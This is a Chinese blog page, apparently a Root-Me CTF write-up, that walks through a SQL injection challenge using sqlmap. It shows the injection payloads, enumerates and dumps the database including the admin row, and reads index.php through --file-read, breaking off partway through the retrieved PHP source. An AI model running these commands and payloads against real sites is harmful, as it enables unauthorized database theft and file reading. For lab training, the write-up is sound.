@@ -1,0 +1,776 @@
+
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="EXP 技术博客">
+  
+  <title>【Root-Me】 SQL injection - file reading | 眈眈探求</title>
+  <link rel="alternate" type="application/atom+xml" title="眈眈探求 RSS" href="/atom.xml">
+  
+    <link rel="icon" type="image/png" sizes="64x64" href="/images/brand/exp-hacker-favicon-eyes.png?v=exp-hacker-20261208-eyes">
+  
+  <link rel="shortcut icon" href="/favicon.ico?v=exp-hacker-20261208-eyes">
+  <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png?v=exp-hacker-20261208-eyes">
+  <link rel="stylesheet" href="/workspace.css?v=39acecbf2345">
+  
+  
+    <link rel="preconnect" href="https://cdn.jsdelivr.net">
+    <meta name="workspace-image-cdn" content="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master" data-root="/">
+  
+  <script>
+    const coverPreference = document.cookie.match(/(?:^|;\s*)exp_cover=(on|off)(?:;|$)/);
+    const densityPreference = document.cookie.match(/(?:^|;\s*)exp_density=(compact|standard|relaxed)(?:;|$)/);
+    document.documentElement.dataset.cover = coverPreference?.[1] || 'on';
+    document.documentElement.dataset.density = densityPreference?.[1] || 'relaxed';
+    const imageCDN = document.querySelector('meta[name="workspace-image-cdn"]');
+    if (imageCDN) {
+      const prefix = imageCDN.content + '/';
+      document.addEventListener('error', event => {
+        const image = event.target;
+        if (!(image instanceof HTMLImageElement)) return;
+        const source = image.currentSrc || image.src;
+        if (source.startsWith(prefix)) {
+          image.removeAttribute('srcset');
+          image.src = imageCDN.dataset.root + source.slice(prefix.length);
+        }
+      }, true);
+    }
+  </script>
+  
+    <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-4642672915857408" crossorigin="anonymous" onerror="document.documentElement.dataset.adsUnavailable='true';document.dispatchEvent(new Event('workspace:adsunavailable'))"></script>
+  
+<meta name="generator" content="Hexo 5.1.1"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
+<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<body>
+  <a class="skip-link" href="#workspace-main">跳到内容</a>
+  <header class="topbar">
+    <button id="nav-toggle" aria-label="切换导航" aria-controls="explorer" aria-expanded="false">☰</button>
+    <a class="brand" href="/">
+      <img src="/images/brand/exp-hacker-favicon-eyes.png" alt="">
+      <span>眈眈探求</span>
+    </a>
+    <button id="search-toggle" class="search-toggle"><span>⌕ 搜索文章</span><kbd>Ctrl K</kbd></button>
+    <details class="settings">
+      <summary>设置</summary>
+      <div class="settings-panel">
+        <label><input id="cover-toggle" type="checkbox"> 显示文章封面</label>
+        <label>阅读密度
+          <select id="density">
+            <option value="relaxed">舒展</option>
+            <option value="standard">标准</option>
+            <option value="compact">紧凑</option>
+          </select>
+        </label>
+      </div>
+    </details>
+    
+      <a class="github-link" target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">Fork Me</a>
+    
+  </header>
+  
+  
+  <div class="shell">
+    <nav class="rail" aria-label="主导航">
+      
+        <a href="/" title="推荐首页" aria-label="推荐首页">⌂</a>
+      
+        <a href="/categories/" title="分类" aria-label="分类">▤</a>
+      
+        <a href="/tags/" title="标签" aria-label="标签">#</a>
+      
+        <a href="/archives/" title="归档" aria-label="归档">◷</a>
+      
+        <a href="/about/" title="关于" aria-label="关于">ⓘ</a>
+      
+        <a href="/friends/" title="公开项目" aria-label="公开项目"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#repositories"></use></svg>
+</a>
+      
+      <div class="rail-social" role="group" aria-label="联系与订阅">
+        <a href="https://github.com/lyy289065406" title="GitHub" aria-label="GitHub" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#github"></use></svg>
+</a>
+        <a href="mailto:exp.lqb@foxmail.com" title="邮箱" aria-label="邮箱"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#mail"></use></svg>
+</a>
+        <a href="https://wpa.qq.com/msgrd?v=3&amp;uin=289065406&amp;site=qq&amp;menu=yes" title="QQ" aria-label="QQ" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#qq"></use></svg>
+</a>
+        <button id="wechat-toggle" type="button" aria-label="微信公众号" aria-expanded="false" aria-controls="wechat-card" popovertarget="wechat-card"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#wechat"></use></svg>
+</button>
+        <a href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#rss"></use></svg>
+</a>
+      </div>
+    </nav>
+    <aside id="explorer" class="explorer">
+      <h2>资源管理器</h2>
+      
+        
+
+  <nav class="site-menu" aria-label="博客菜单">
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>爬虫工具</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-tools.github.io/threat-broadcast/">威胁情报</a><a target="_blank" rel="noopener" href="https://exp-tools.github.io/steam-discount/">STEAM 特惠</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>娱乐资源</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-games.github.io/OldGame-Roms/">怀旧游戏</a><a target="_blank" rel="noopener" href="https://exp-games.github.io/Pokemon-Roms/">口袋妖怪</a><a target="_blank" rel="noopener" href="https://exp-res.github.io/film-tv/">经典影视</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>专题教程</summary>
+          <div class="site-submenu">
+            <a href="https://exp-blog.com/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a><a href="https://exp-blog.com/categories/AI/">人工智能</a><a href="https://exp-blog.com/categories/%E9%9F%B3%E4%B9%90/">流行声乐</a><a href="https://exp-blog.com/safe/ctf/ctf-jie-ti-bao-gao-dao-hang/">CTF 解题报告</a><a href="https://exp-blog.com/algorithm/poj-shi-ti-fen-lei/">POJ 解题报告</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>关于</summary>
+          <div class="site-submenu">
+            <a href="/about">关于我</a><a href="/contact">文章解锁指引</a><a target="_blank" rel="noopener" href="https://github.com/sponsors/lyy289065406">请我舔冻柠</a><a target="_blank" rel="noopener" href="https://lyy289065406.github.io/sponsor/">请我饮早茶</a><a target="_blank" rel="noopener" href="https://ko-fi.com/exppoc">请我喝咖啡</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <a target="_blank" rel="noopener" href="https://exp-tools.github.io/site-package/">站长工具</a>
+      
+    
+  </nav>
+
+
+      
+      <h3>技术分类</h3>
+      <nav aria-label="技术分类">
+        <ul class="tree-list">
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a>
+              <span class="tree-list-count">43</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/AI/">AI</a>
+              <span class="tree-list-count">33</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%AE%97%E6%B3%95/">算法</a>
+              <span class="tree-list-count">156</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%87%91%E8%9E%8D/">金融</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%BB%9C%E5%8D%8F%E8%AE%AE/">网络协议</a>
+              <span class="tree-list-count">5</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/CTF/">CTF</a>
+              <span class="tree-list-count">114</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%89%E5%85%A8/">安全</a>
+              <span class="tree-list-count">11</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%9C%B0%E5%A4%96%E6%8E%A2%E7%B4%A2/">地外探索</a>
+              <span class="tree-list-count">1</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E5%B7%A5%E5%85%B7/">开发/工具</a>
+              <span class="tree-list-count">12</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E8%AF%AD%E8%A8%80/">开发/语言</a>
+              <span class="tree-list-count">19</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%97%85%E8%A1%8C/">旅行</a>
+              <span class="tree-list-count">7</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%B9%E5%99%A8/">容器</a>
+              <span class="tree-list-count">4</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E8%BD%AF%E4%BB%B6%E9%85%8D%E7%BD%AE%E7%AE%A1%E7%90%86/">软件配置管理</a>
+              <span class="tree-list-count">10</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B7%B1%E5%BA%A6%E5%AD%A6%E4%B9%A0/">深度学习</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%95%B0%E6%8D%AE%E5%BA%93/">数据库</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%AB%99%E5%BB%BA%E8%AE%BE/">网站建设</a>
+              <span class="tree-list-count">16</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E5%B7%A5%E7%A8%8B/">系统工程</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E6%9E%B6%E6%9E%84/">系统架构</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BF%83%E8%B7%AF%E5%8E%86%E7%A8%8B/">心路历程</a>
+              <span class="tree-list-count">15</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%9F%B3%E4%B9%90/">音乐</a>
+              <span class="tree-list-count">31</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B8%B8%E6%88%8F%E5%BC%80%E5%8F%91/">游戏开发</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%88%AC%E8%99%AB/">爬虫</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+        </ul>
+      </nav>
+      
+    </aside>
+    <div class="editor">
+      <nav class="tabs" id="workspace-tabs" aria-label="打开的页面">
+        <a class="tab" href="/">⌂ 推荐首页</a>
+        
+          <span class="tab" aria-current="page">【Root-Me】 SQL injection - file reading</span>
+        
+      </nav>
+      <main id="workspace-main">
+<div class="reading has-outline">
+  <article id="workspace-article" 
+    data-copy-min="120"
+    data-copy-origin="眈眈探求" data-copy-author="EXP"
+    data-copy-url="https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-file-reading/" data-copy-description="本文章著作权归作者所有，任何形式的转载都请注明出处。"
+  >
+    <div class="breadcrumb">
+      <a href="/archives/">文章</a>
+      
+        / <a href="/categories/CTF/">CTF</a>
+      
+    </div>
+    <h1>【Root-Me】 SQL injection - file reading</h1>
+    <p class="meta">EXP · 2019-12-05</p>
+    
+      <div class="prose" id="article-body"><ul>
+<li>来源：<a target="_blank" rel="noopener" href="https://www.root-me.org/">Root-Me</a></li>
+<li>题型：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/">Web-Server</a></li>
+<li>题目：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/SQL-injection-file-reading">SQL injection - file reading</a></li>
+<li>分数：40 Points</li>
+</ul>
+<hr>
+<h2 id="找到注入点"><a href="#找到注入点" class="headerlink" title="找到注入点"></a>找到注入点</h2><p>利用 SQL 注入读取服务器文件。</p>
+<p>首先要找到注入点，为了提高效率可以直接使用 sqlmap ，测试发现注入点在这个页面：</p>
+<p><a target="_blank" rel="noopener" href="http://challenge01.root-me.org/web-serveur/ch31/?action=members&amp;id=1">http://challenge01.root-me.org/web-serveur/ch31/?action=members&amp;id=1</a></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/01.png"></p>
+<p>通过 sqlmap 扫描发现这是 <strong>MySQL</strong> 数据库，且此处同时存在 4 个注入漏洞：</p>
+<ul>
+<li>基于布尔注入</li>
+<li>基于错误注入</li>
+<li>基于延时注入</li>
+<li>UNION 横向越权（<strong>只有这个漏洞可以用于文件读取</strong>）</li>
+</ul>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1"
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . ["]     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 21:56:34 /2019-03-17/
+
+[21:56:34] [INFO] resuming back-end DBMS 'mysql'
+[21:56:34] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: action=members&id=1 AND 5971=5971
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: action=members&id=1 AND (SELECT 6075 FROM(SELECT COUNT(*),CONCAT(0x7178627171,(SELECT (ELT(6075=6075,1))),0x716a627671,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind
+    Payload: action=members&id=1 AND SLEEP(5)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 4 columns
+    Payload: action=members&id=-8544 UNION ALL SELECT NULL,CONCAT(0x7178627171,0x5978584957435676765770754d7146467161426b7448577759637646646a44457458776c4975444b,0x716a627671),NULL,NULL-- TLgI
+---
+[21:56:47] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[21:56:47] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 21:56:47 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/02.png"></p>
+<hr>
+<h2 id="拖库"><a href="#拖库" class="headerlink" title="拖库"></a>拖库</h2><p>这里暂且先不用人工方式构造 payload ，先直接用 sqlmap 解题。</p>
+<h3 id="获取数据库"><a href="#获取数据库" class="headerlink" title="获取数据库"></a>获取数据库</h3><p>先获取所有数据库的库名：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1" --dbs
+
+---
+[22:02:30] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[22:02:30] [INFO] fetching database names
+[22:02:30] [INFO] used SQL query returns 2 entries
+[22:02:30] [INFO] resumed: 'information_schema'
+[22:02:30] [INFO] resumed: 'c_webserveur_31'
+available databases [2]:
+[*] c_webserveur_31
+[*] information_schema<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/03.png"></p>
+<p>再查到当前数据库是 <code>c_webserveur_31</code> ：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1" --current-db
+
+---
+[22:18:40] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[22:18:40] [INFO] fetching current database
+current database: 'c_webserveur_31'<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/04.png"></p>
+<hr>
+<h3 id="获取数据表"><a href="#获取数据表" class="headerlink" title="获取数据表"></a>获取数据表</h3><p>继而查询当前库中的所有数据表，只有 <code>member</code> 一张表：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1" -D c_webserveur_31 --tables
+
+---
+[22:21:05] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[22:21:05] [INFO] fetching tables for database: 'c_webserveur_31'
+[22:21:05] [INFO] used SQL query returns 1 entry
+Database: c_webserveur_31
+[1 table]
++--------+
+| member |
++--------+<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/05.png"></p>
+<hr>
+<h3 id="获取表结构"><a href="#获取表结构" class="headerlink" title="获取表结构"></a>获取表结构</h3><p>再查询数据表 <code>member</code> 的表结构：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1" -D c_webserveur_31 -T member --columns
+
+---
+[22:22:44] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[22:22:44] [INFO] fetching columns for table 'member' in database 'c_webserveur_31'
+[22:22:44] [INFO] used SQL query returns 4 entries
+[22:22:44] [INFO] resumed: 'member_id','int(1)'
+[22:22:44] [INFO] resumed: 'member_login','varchar(20)'
+[22:22:44] [INFO] resumed: 'member_password','varchar(1000)'
+[22:22:44] [INFO] resumed: 'member_email','varchar(50)'
+Database: c_webserveur_31
+Table: member
+[4 columns]
++-----------------+---------------+
+| Column          | Type          |
++-----------------+---------------+
+| member_email    | varchar(50)   |
+| member_id       | int(1)        |
+| member_login    | varchar(20)   |
+| member_password | varchar(1000) |
++-----------------+---------------+<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/06.png"></p>
+<hr>
+<h3 id="获取表数据"><a href="#获取表数据" class="headerlink" title="获取表数据"></a>获取表数据</h3><p>最后查询表数据，数据只有一行，记录了 admin 的账密，但是密码被加密处理过了：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1" -D c_webserveur_31 -T member --dump
+
+---
+[22:25:13] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[22:25:13] [INFO] fetching columns for table 'member' in database 'c_webserveur_31'
+[22:25:13] [INFO] used SQL query returns 4 entries
+[22:25:13] [INFO] resumed: 'member_id','int(1)'
+[22:25:13] [INFO] resumed: 'member_login','varchar(20)'
+[22:25:13] [INFO] resumed: 'member_password','varchar(1000)'
+[22:25:13] [INFO] resumed: 'member_email','varchar(50)'
+[22:25:13] [INFO] fetching entries for table 'member' in database 'c_webserveur_31'
+[22:25:13] [INFO] used SQL query returns 1 entry
+Database: c_webserveur_31
+Table: member
+[1 entry]
++-----------+--------------+-------------------------------+----------------------------------------------------------+
+| member_id | member_login | member_email                  | member_password                                          |
++-----------+--------------+-------------------------------+----------------------------------------------------------+
+| 1         | admin        | admin@super-secure-webapp.org | VA5QA1cCVQgPXwEAXwZVVVsHBgtfUVBaV1QEAwIFVAJWAwBRC1tRVA== |
++-----------+--------------+-------------------------------+----------------------------------------------------------+
+
+[22:25:13] [INFO] table 'c_webserveur_31.member' dumped to CSV file 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org\dump\c_webserveur_31\member.csv'
+[22:25:13] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 22:25:13 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<hr>
+<h2 id="读取-index-页面的源码文件"><a href="#读取-index-页面的源码文件" class="headerlink" title="读取 index 页面的源码文件"></a>读取 index 页面的源码文件</h2><h3 id="推测文件绝对路径"><a href="#推测文件绝对路径" class="headerlink" title="推测文件绝对路径"></a>推测文件绝对路径</h3><p>由于我们不知道 admin 密码的加密方式，因此无法获得真正的密码。</p>
+<p>但是很可能在页面验证登陆账密的时候，会提供相关的代码逻辑，因此我们下一步就是尝试获取认证页面的源码。虽然题目没有说明页面的文件名称，但是不难猜测就是 <code>index.php</code> 或 <code>index.html</code> 。</p>
+<p>访问页面 <a target="_blank" rel="noopener" href="http://challenge01.root-me.org/web-serveur/ch31/index.php">http://challenge01.root-me.org/web-serveur/ch31/index.php</a> 没有 404 报错，说明 index.php 文件是存在的。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/07.png"></p>
+<p>但是要通过数据读取文件，是需要知道文件的绝对路径的。</p>
+<p>文件路径可以在页面尝试通过路径穿越进行试探，例如向前穿越两个目录，访问这个页面：</p>
+<p><a target="_blank" rel="noopener" href="http://challenge01.root-me.org/web-serveur/ch31/index.php">http://challenge01.root-me.org/web-serveur/ch31/../../web-serveur/ch31/index.php</a></p>
+<p>因为可以正常访问且没有报 404 错误，因此可以知道路径 <code>/web-serveur/ch31/index.php</code> 是存在的。</p>
+<p>但这还不是绝对路径，因为直接访问页面 <a target="_blank" rel="noopener" href="http://challenge01.root-me.org/">http://challenge01.root-me.org/</a> 列印了所有 RootMe 挑战的分类目录，其中还有一层 <code>Parent directory</code> 父目录，说明之前至少还有一级目录。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/08.png"></p>
+<p>虽然从 Web 页面无法查到这级父目录的名称，不过可以从需要通过 <strong>WebSSH</strong> 的其他挑战查到这个目录，例如这个挑战： <a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/App-System/ELF32-Stack-buffer-overflow-basic-1">ELF x86 - Stack buffer overflow basic 1</a> 。登陆 WebSSH 后，可以查到这两类挑战的共同父级目录名为 <code>/challenge</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/09.png"></p>
+<hr>
+<h3 id="读取文件内容"><a href="#读取文件内容" class="headerlink" title="读取文件内容"></a>读取文件内容</h3><p>拼接起来就可以得到 <code>index.php</code> 页面文件的绝对路径为 <code>/challenge/web-serveur/ch31/index.php</code></p>
+<p>此时就可以通过 sqlmap 的 <code>--file-read</code> 参数下载这个文件了：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -u "http://challenge01.root-me.org/web-serveur/ch31/?action=members&id=1" --file-read /challenge/web-serveur/ch31/index.php
+
+[22:50:09] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx
+back-end DBMS: MySQL >= 5.0
+[22:50:09] [INFO] fingerprinting the back-end DBMS operating system
+[22:50:09] [INFO] the back-end DBMS operating system is Linux
+[22:50:10] [INFO] fetching file: '/challenge/web-serveur/ch31/index.php'
+do you want confirmation that the remote file '/challenge/web-serveur/ch31/index.php' has been successfully downloaded from the back-end DBMS file system? [Y/n] Y
+[22:50:16] [INFO] the local file 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org\files\_challenge_web-serveur_ch31_index.php' and the remote file '/challenge/web-serveur/ch31/index.php' have the same size (3113 B)
+files saved to [1]:
+[*] C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org\files\_challenge_web-serveur_ch31_index.php (same file)
+
+[22:50:16] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 22:50:16 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/10.png"></p>
+<p>查看下载到的文件内容如下：</p>
+<pre class="line-numbers language-php"><code class="language-php"><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>html</span><span class="token punctuation">></span></span></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>header</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>title</span><span class="token punctuation">></span></span></span><span class="token constant">SQL</span> injection <span class="token operator">-</span> <span class="token constant">FILE</span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>title</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>header</span><span class="token punctuation">></span></span></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>body</span><span class="token punctuation">></span></span></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>h3</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>a</span> <span class="token attr-name">href</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>?action<span class="token punctuation">=</span>login<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>Authentication<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>a</span><span class="token punctuation">></span></span></span><span class="token operator">&amp;</span>nbsp<span class="token punctuation">;</span><span class="token operator">|</span><span class="token operator">&amp;</span>nbsp<span class="token punctuation">;</span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>a</span> <span class="token attr-name">href</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>?action<span class="token punctuation">=</span>members<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>Members<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>a</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>h3</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>hr</span> <span class="token punctuation">/></span></span></span>
+
+<span class="token delimiter">&lt;?php</span>
+
+<span class="token function">define</span><span class="token punctuation">(</span><span class="token string">'SQL_HOST'</span><span class="token punctuation">,</span>      <span class="token string">':/var/run/mysqld/mysqld3-web-serveur-ch31.sock'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token function">define</span><span class="token punctuation">(</span><span class="token string">'SQL_DB'</span><span class="token punctuation">,</span>        <span class="token string">'c_webserveur_31'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token function">define</span><span class="token punctuation">(</span><span class="token string">'SQL_LOGIN'</span><span class="token punctuation">,</span>     <span class="token string">'c_webserveur_31'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
